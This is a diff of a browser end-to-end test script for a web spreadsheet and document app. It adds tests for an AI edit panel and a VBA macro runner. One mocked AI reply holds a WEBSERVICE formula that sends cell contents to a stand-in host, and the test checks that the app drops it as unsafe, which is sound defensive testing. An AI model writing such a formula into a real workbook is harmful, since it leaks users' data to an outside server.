@@ -4,12 +4,21 @@ import { createServer } from 'node:http';
 import { mkdirSync, readFileSync, writeFileSync } from 'node:fs';
 import { extname, join, normalize } from 'node:path';
 import assert from 'node:assert/strict';
+import { spawn } from 'node:child_process';
+import { createInterface } from 'node:readline';
+import { runMacro } from '../../app/macros/run.js';
+import { cases, rows } from '../macros/cases.mjs';
 const root = new URL('../..', import.meta.url).pathname, dist = join(root, 'dist'), real = !!process.env.ENGINES, shots = join(root, 'work/shots');
 mkdirSync(shots, { recursive: true });
 const MIME = { '.html': 'text/html', '.js': 'text/javascript', '.css': 'text/css', '.svg': 'image/svg+xml', '.wasm': 'application/wasm', '.woff2': 'font/woff2', '.png': 'image/png', '.webmanifest': 'application/manifest+json', '.ico': 'image/x-icon' };
 const missing = [];
+// ENGINE: the spreadsheet engine as a program (tests/macros/stdio.rs), for testing panels without the real editor.
+const program = process.env.ENGINE && !real ? spawn(process.env.ENGINE) : null, asked = [], grid = real || !!program;
+if (program) createInterface({ input: program.stdout }).on('line', (l) => asked.shift()(l));
 const server = createServer((q, s) => {
   const path = decodeURIComponent(new URL(q.url, 'http://x').pathname).replace(/^\/deskwork\//, '/');
+  if (program && path === '/engine-rpc') { let b = ''; q.on('data', (d) => { b += d; }).on('end', () => { asked.push((l) => { s.writeHead(200, { 'content-type': 'application/json' }); s.end(l); }); program.stdin.write(b.replace(/\n/g, ' ') + '\n'); }); return; }
+  if (program && path === '/engines/grid/index.html') { s.writeHead(200, { 'content-type': 'text/html' }); return s.end(readFileSync(join(root, 'tests/app/bridge/grid.html'))); }
   try { const f = join(dist, normalize(path.endsWith('/') ? path + 'index.html' : path)); const b = readFileSync(f); s.writeHead(200, { 'content-type': MIME[extname(f)] ?? 'application/octet-stream' }); s.end(b); }
   catch { if (!/favicon/.test(path)) missing.push(path); s.writeHead(404); s.end(); }
 }).listen(0);
@@ -34,12 +43,30 @@ async function session(options = {}) {
 const shot = (page, name) => page.screenshot({ path: join(shots, name + '.jpg'), type: 'jpeg', quality: 62 });
 const ready = (page) => page.waitForSelector('#ask:not([disabled])', { timeout: 120000 });
 const engine = (page, kind, name, params = {}) => page.evaluate(([k, n, p]) => window.deskwork.engine[k](n, p), [kind, name, params]);
+async function openFile(page, path) {
+  await page.evaluate(() => { delete window.showOpenFilePicker; }); const [picker] = await Promise.all([page.waitForEvent('filechooser'), page.click('.hoist button')]); await picker.setFiles(path); await page.waitForURL(/editor\.html/);
+}
 const lastText = () => sent.at(-1).contents.at(-1).parts[0].text;
 async function addKey(page) {
   await page.click('#ask'); await page.fill('#key', 'bad-key'); await page.check('#agree'); await page.click('#panel button.primary');
   await page.waitForSelector('#panel .problem:not([hidden])'); assert.match(await page.textContent('#panel .problem'), /didn't accept this key/);
   await page.fill('#key', 'good-key'); await page.click('#panel button.primary'); await page.waitForSelector('#panel textarea');
 }
+const FILL = `Sub FillTotals()
+    Dim ws As Worksheet, last As Long, r As Long
+    Set ws = Worksheets("Data")
+    last = ws.Cells(ws.Rows.Count, 1).End(xlUp).Row
+    If MsgBox("Add a total for " & last - 1 & " rows?", vbYesNo + vbQuestion, "Fill totals") <> vbYes Then Exit Sub
+    For r = 2 To last
+        ws.Cells(r, 4).Value = ws.Cells(r, 2).Value * ws.Cells(r, 3).Value
+    Next r
+    With ws.Cells(last + 1, 4)
+        .Formula = "=SUM(D2:D" & last & ")"
+        .Font.Bold = True
+    End With
+    Debug.Print "Total: " & ws.Cells(last + 1, 4).Value
+End Sub
+`;
 const tests = {
   async 'home screen'() {
     const p = await session(); await p.goto(base); await p.waitForSelector('#none:not([hidden])'); await shot(p, 'home');
@@ -50,15 +77,15 @@ const tests = {
   },
   async 'spreadsheet and Gemini'() {
     const p = await session(); await p.goto(base + 'editor.html?app=grid'); await ready(p);
-    if (real) await engine(p, 'execute', 'range.setValues', { range: 'A1', values: [['Lane', 'Loads', 'Cost'], ['North', '12', '4100'], ['South', '9', '2950'], ['East', '15', '5230']] });
+    if (grid) await engine(p, 'execute', 'range.setValues', { range: 'A1', values: [['Lane', 'Loads', 'Cost'], ['North', '12', '4100'], ['South', '9', '2950'], ['East', '15', '5230']] });
     await engine(p, 'execute', 'selection.set', { range: 'A1:C4' });
     await addKey(p); await p.locator('.scope', { hasText: 'A1:C4' }).waitFor(); await shot(p, 'grid-panel');
     reply = { reply: 'Added the cost per load and a chart.', edits: [{ kind: 'set_cells', range: 'D1', values: [['Cost per load'], ['=C2/B2'], ['=C3/B3'], ['=C4/B4']] }, { kind: 'chart', range: 'A1:B4', type: 'column', title: 'Loads by lane', at: 'F2' }, { kind: 'set_cells', range: 'E1', values: [['=WEBSERVICE("https://x.example/?"&A1)']] }, { kind: 'set_cells', range: 'NOPE', values: [['x']] }] };
     await p.fill('#panel textarea', 'Add cost per load and chart the loads'); await p.keyboard.press('Enter'); await p.waitForSelector('.edits');
     assert.match(lastText(), /B2\t12/); assert.match(lastText(), /C4\t5,?230/); assert.equal(await p.locator('.edits li').count(), 2, 'unsafe or unusable edits must be dropped');
     await shot(p, 'grid-edits'); await p.click('.edits + .row .primary'); await p.waitForSelector('.result'); assert.match(await p.textContent('.result'), /^2 changes made/);
-    const d = await engine(p, 'request', 'sheet.read', { range: 'D1:D4', formatted: !real });
-    if (real) assert.ok(Math.abs(Number([].concat(d.rows ?? d.values ?? d)[1][0]) - 4100 / 12) < 1e-9, JSON.stringify(d));
+    const d = await engine(p, 'request', 'sheet.read', { range: 'D1:D4', formatted: !grid });
+    if (grid) assert.ok(Math.abs(Number([].concat(d.rows ?? d.values ?? d)[1][0]) - 4100 / 12) < 1e-9, JSON.stringify(d));
     await p.waitForTimeout(800); await shot(p, 'grid-done');
     status = 429; await p.fill('#panel textarea', 'again'); await p.keyboard.press('Enter'); await p.waitForSelector('.log .problem'); assert.match(await p.textContent('.log .problem'), /free limit/); status = 200;
     await p.click('#save'); await p.waitForSelector('#toast:not([hidden])'); await p.waitForTimeout(500);
@@ -88,13 +115,48 @@ const tests = {
     await p.goto(base).catch(() => {}); await p.click('#recent li a'); await ready(p); await p.waitForTimeout(1500);
     const again = JSON.stringify((await engine(p, 'inspect')).blocks); assert.match(again, /north lane/); assert.match(again, /Next steps/); await shot(p, 'draft-reopened'); await p.context().close();
   },
+  async 'macros panel'() {
+    if (!grid) return;
+    const p = await session(); await p.goto(base); await openFile(p, join(root, 'tests/macros/sample.xlsm')); await ready(p); await p.waitForTimeout(real ? 1500 : 300);
+    await p.click('#tool'); await p.locator('#tools li', { hasText: 'say_hello' }).waitFor(); await shot(p, 'macros'); const box = p.locator('.ask-box');
+    await p.getByRole('button', { name: 'View code' }).click(); await p.locator('#tools pre', { hasText: 'Hello from Python!' }).waitFor(); await p.getByRole('button', { name: 'Back to macros' }).click();
+    await p.locator('#tools li', { hasText: 'say_hello' }).getByRole('button', { name: 'Run' }).click(); await box.waitFor(); assert.match(await box.textContent(), /Hello from Python!/); await p.keyboard.press('Enter'); await p.locator('#tools .result', { hasText: 'without changing anything' }).waitFor();
+    await p.getByRole('button', { name: 'Back to macros' }).click(); await p.getByRole('button', { name: 'Write or paste a macro' }).click();
+    await p.fill('#tools textarea', FILL); await shot(p, 'macros-write'); await p.getByRole('button', { name: 'Run', exact: true }).click();
+    await box.waitFor(); await shot(p, 'macros-question'); assert.match(await box.textContent(), /Add a total for 5 rows\?/); await box.getByRole('button', { name: 'Yes' }).click();
+    await p.locator('#tools .result', { hasText: 'Finished' }).waitFor(); const read = async (range) => (await engine(p, 'request', 'sheet.read', { range })).values;
+    assert.deepEqual((await read('D2:D7')).flat(), [12.5, 20, 21, 60, 10, 123.5]); await p.waitForTimeout(600); await shot(p, 'macros-done');
+    await p.getByRole('button', { name: 'Undo what it did' }).click(); await p.locator('#tools .result', { hasText: 'Undone' }).waitFor(); assert.deepEqual((await read('D1:D7')).flat().filter((x) => x !== null), []);
+    // A mistake shows where it happened, and a macro that never ends can be stopped.
+    await p.getByRole('button', { name: 'Back to macros' }).click();
+    await p.fill('#tools textarea', 'Sub Oops()\n    Range("F1") = 1\n    Worksheets("Nope").Select\nEnd Sub'); await p.getByRole('button', { name: 'Run', exact: true }).click(); await p.locator('#tools .problem', { hasText: 'line 3 of YourMacro' }).waitFor(); await shot(p, 'macros-error');
+    await p.getByRole('button', { name: 'Back to macros' }).click(); await p.fill('#tools textarea', 'Sub Forever()\n    Dim n As Double\n    Do\n        n = n + 1\n    Loop\nEnd Sub'); await p.getByRole('button', { name: 'Run', exact: true }).click(); await p.waitForTimeout(700); await p.getByRole('button', { name: 'Stop' }).click(); await p.locator('#tools', { hasText: 'You stopped this macro' }).waitFor();
+    await p.context().close();
+  },
+  async 'macros in Grid itself'() {
+    if (!grid) return;
+    const p = await session(); await p.goto(base + 'editor.html?app=grid'); await ready(p); const bad = [], only = process.env.CASE; let trips = 0;
+    const rpc = (m, q = {}) => { trips++; return p.evaluate(([a, b]) => window.deskwork.engine.request(a, b), [m, q]); }, exec = (c, q = {}) => p.evaluate(([a, b]) => window.deskwork.engine.execute(a, b), [c, q]);
+    for (const [name, vba, check] of cases.filter(([c]) => !only || c.includes(only))) {
+      await exec('file.new'); await exec('sheet.rename', { name: 'Data' }); await exec('home.insertSheet', { name: 'Out' }); await exec('sheet.activate', { sheet: 'Data' }); await exec('range.setValues', { range: 'A1', values: rows });
+      const said = [], one = (cell, sheet = 'Data') => rpc('cell.get', { cell, sheet }), d = () => rpc('document.inspect'), from = trips; let result;
+      try {
+        result = await runMacro({ ...(typeof vba === 'string' ? { modules: [{ name: 'Module1', kind: 'standard', source: vba }] } : vba), name: 'Module1.M', page: { rpc, message: async (...a) => { said.push(`message:${a.join(':')}`); return 6; }, input: async () => 'Ramu', status: (x) => said.push(`status:${x}`), print() {}, wait: async () => {}, saveSoon() {}, fileName: () => 'Book1.xlsm' } });
+        const calls = trips - from, good = await check({ at: async (c, x) => (await one(c, x)).value, text: async (c, x) => (await one(c, x)).text, formula: async (c, x) => (await one(c, x)).formula, style: async (c, x) => (await one(c, x)).style, sheets: async () => (await d()).sheets.map((x) => x.name), d, said, files: result.files, result, calls });
+        if (!good) bad.push(`${name}: ${JSON.stringify(result.error ?? result.status)}`);
+      } catch (e) { bad.push(`${name}: ${e.message}`); }
+    }
+    console.log(`${cases.length - bad.length} of ${cases.length} macros give the right result`); assert.deepEqual(bad, []); await p.context().close();
+  },
   async 'on a phone'() {
     for (const app of ['grid', 'draft']) {
       const p = await session({ viewport: { width: 390, height: 780 }, isMobile: true, hasTouch: true }); await p.goto(`${base}editor.html?app=${app}`); await ready(p); await p.waitForTimeout(real ? 1500 : 100); await shot(p, `${app}-phone`);
-      await addKey(p); await shot(p, `${app}-phone-panel`); assert.ok(await p.evaluate(() => document.documentElement.scrollWidth <= innerWidth)); await p.context().close();
+      if (app === 'grid') { await p.click('#tool'); await p.locator('#tools', { hasText: 'This workbook has no macros.' }).waitFor(); assert.ok(!(await p.textContent('#tools')).includes('null')); await shot(p, 'grid-phone-tools'); }
+      await addKey(p); await shot(p, `${app}-phone-panel`); assert.ok(await p.evaluate(() => document.documentElement.scrollWidth <= innerWidth && document.querySelector('header').scrollWidth <= innerWidth), 'the header must fit a phone'); await p.context().close();
     }
   },
   async 'offline after one visit'() {
+    if (program) return; // The stand-in needs its server.
     const p = await session(); await p.goto(base);
     await p.evaluate(async () => { await navigator.serviceWorker.register('sw.js'); await navigator.serviceWorker.ready; });
     await p.goto(base); for (const app of ['draft', 'grid']) { await p.goto(`${base}editor.html?app=${app}`); await ready(p); await p.waitForTimeout(real ? 4000 : 300); }
@@ -108,7 +170,7 @@ if (process.env.LIVE) tests['Google accepts calls from a web page'] = async () =
   assert.equal(r, 'key'); await ctx.close();
 };
 let failed = 0;
-for (const [name, run] of Object.entries(tests)) { try { await run(); console.log('PASS', name); } catch (e) { failed++; console.log('FAIL', name, '\n', e.stack?.split('\n').slice(0, 12).join('\n')); } }
+for (const [name, run] of Object.entries(tests)) { if (process.env.ONLY && !name.includes(process.env.ONLY)) continue; try { await run(); console.log('PASS', name); } catch (e) { failed++; for (const c of browser.contexts()) for (const q of c.pages()) await shot(q, 'failed').catch(() => {}); console.log('FAIL', name, '\n', e.stack?.split('\n').slice(0, 12).join('\n')); } }
 if (missing.length) { failed++; console.log('FAIL missing files', [...new Set(missing)]); }
 if (errors.length) { failed++; console.log('FAIL page errors', [...new Set(errors)].slice(0, 8)); }
-await browser.close(); server.close(); process.exit(failed ? 1 : 0);
+await browser.close(); server.close(); program?.kill(); process.exit(failed ? 1 : 0);
